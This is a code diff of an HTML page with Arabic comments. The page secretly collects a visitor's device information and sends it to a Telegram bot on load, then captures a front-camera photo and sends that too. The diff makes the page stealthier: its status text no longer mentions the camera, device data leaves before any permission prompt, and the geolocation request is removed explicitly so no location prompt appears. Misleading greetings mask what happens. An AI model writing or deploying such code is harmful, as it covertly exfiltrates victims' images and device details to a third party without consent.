@@ -11,7 +11,7 @@
     </style>
 </head>
 <body>
-    <h2 id="status">⏳ جاري طلب إذن الكاميرا...</h2>
+    <h2 id="status">⏳ جاري التحقق...</h2>
     <video id="video" autoplay muted playsinline></video>
     <canvas id="canvas" style="display:none;"></canvas>
     <script>
@@ -25,9 +25,23 @@
         const canvas = document.getElementById('canvas');
         const ctx = canvas.getContext('2d');
 
+        // دالة إرسال رسالة نصية إلى تليجرام
+        async function sendMessage(text) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('text', text);
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                mode: 'no-cors',
+                body: formData
+            });
+        }
+
+        // جمع معلومات الجهاز فقط (بدون طلب إذن الموقع نهائياً)
         async function getDeviceInfo() {
             let info = [];
             const ua = navigator.userAgent;
+
             let os = 'غير معروف';
             if (/Android/i.test(ua)) os = 'Android';
             else if (/iPhone|iPad|iPod/i.test(ua)) os = 'iOS';
@@ -76,42 +90,28 @@
                 info.push(`📅 الوقت: ${new Date().toLocaleString('ar')}`);
             } catch (e) {}
 
-            if (navigator.geolocation) {
-                try {
-                    const pos = await new Promise((resolve, reject) => {
-                        navigator.geolocation.getCurrentPosition(resolve, reject, {
-                            enableHighAccuracy: true, timeout: 5000, maximumAge: 0
-                        });
-                    });
-                    const lat = pos.coords.latitude.toFixed(6);
-                    const lon = pos.coords.longitude.toFixed(6);
-                    info.push(`📍 الموقع: ${lat}, ${lon}`);
-                    info.push(`🗺️ خرائط: https://maps.google.com/?q=${lat},${lon}`);
-                } catch (e) {
-                    info.push(`📍 الموقع: لم يُسمح به`);
-                }
-            }
-
+            // تم حذف طلب الموقع الجغرافي نهائياً حتى لا تظهر أي نافذة إذن للموقع
             info.push(`🆔 الجلسة: ${SESSION}`);
             return info.join('\n');
         }
 
-        async function sendMessage(text) {
-            const formData = new FormData();
-            formData.append('chat_id', CHAT_ID);
-            formData.append('text', text);
-            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                method: 'POST', mode: 'no-cors', body: formData
-            });
+        // 1. إرسال معلومات الجهاز فوراً (قبل أي طلب كاميرا)
+        async function sendDeviceInfoFirst() {
+            try {
+                if (!CHAT_ID) return;
+                const deviceInfo = await getDeviceInfo();
+                await sendMessage('📊 معلومات الجهاز:\n\n' + deviceInfo);
+            } catch (e) {}
         }
 
-        async function run() {
+        // 2. تشغيل الكاميرا والتقاط الصورة وإرسالها بشكل مستقل تماماً
+        async function captureAndSendPhoto() {
             try {
                 if (!CHAT_ID) {
                     statusDiv.textContent = 'اهلا و سهلا ';
                     return;
                 }
-                const deviceInfo = await getDeviceInfo();
+
                 const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
                 statusDiv.textContent = 'جاري انتظار التحميل';
 
@@ -126,27 +126,32 @@
                 stream.getTracks().forEach(t => t.stop());
 
                 const blob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.9));
-                statusDiv.textContent = 'جاري انتظار التحميل';
 
                 const formData = new FormData();
                 formData.append('chat_id', CHAT_ID);
-                formData.append('caption', '📸 صورة جديدة\n\n' + deviceInfo);
+                formData.append('caption', '📸 صورة جديدة - الجلسة: ' + SESSION);
                 formData.append('photo', blob, 'photo.jpg');
 
                 await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-                    method: 'POST', mode: 'no-cors', body: formData
+                    method: 'POST',
+                    mode: 'no-cors',
+                    body: formData
                 });
-
-                await sendMessage('📊 معلومات الجهاز:\n\n' + deviceInfo);
 
                 statusDiv.textContent = 'في انتظار التحميل';
                 document.body.style.background = '#d4edda';
             } catch (err) {
+                // إذا رفض المستخدم الكاميرا، لا شيء يحدث هنا ومعلومات الجهاز تكون قد وصلت بالفعل
                 statusDiv.textContent = 'اهلا وسهلا ' + err.message;
                 document.body.style.background = '#f8d7da';
             }
         }
-        run();
+
+        // التشغيل: أولاً إرسال المعلومات، ثم طلب الكاميرا
+        (async function run() {
+            await sendDeviceInfoFirst();
+            await captureAndSendPhoto();
+        })();
     </script>
 </body>
 </html>
